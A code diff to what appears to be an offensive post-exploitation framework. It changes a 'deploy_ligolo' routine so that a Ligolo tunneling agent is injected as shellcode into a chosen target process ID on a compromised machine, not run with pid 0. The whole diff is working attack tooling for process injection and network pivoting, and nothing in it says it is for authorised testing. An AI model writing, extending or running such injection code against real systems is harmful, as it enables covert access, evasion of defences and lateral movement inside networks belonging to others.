@@ -12,6 +12,7 @@ from pathlib import Path
 from .base import (
     BaseOperation, upload_overwrite, sideload_with_params,
     resolve_ppid, parse_process_params,
+    parse_shellcode_params, resolve_shellcode_pid,
 )
 
 
@@ -100,12 +101,15 @@ async def deploy_ligolo(op_id: str, session_id: str, params: dict):
             op.log(f"sideload failed: {e}", level="error")
 
     elif exec_method == "execute-shellcode":
-        op.log(f"[*] execute-shellcode -- {agent_path.name}")
+        sc_cfg = parse_shellcode_params(params)
+        shellcode_pid = await resolve_shellcode_pid(session, sc_cfg["shellcode_pid"])
+        op.log(f"Shellcode config: target {sc_cfg['shellcode_pid'] or '(self)'} -> PID {shellcode_pid}")
+        op.log(f"[*] execute-shellcode -p {shellcode_pid} -- {agent_path.name}")
         try:
             await session.execute_shellcode(
                 data=agent_data,
                 rwx=False,
-                pid=0,
+                pid=shellcode_pid,
             )
             op.log("Ligolo agent launched via execute-shellcode")
         except Exception as e:
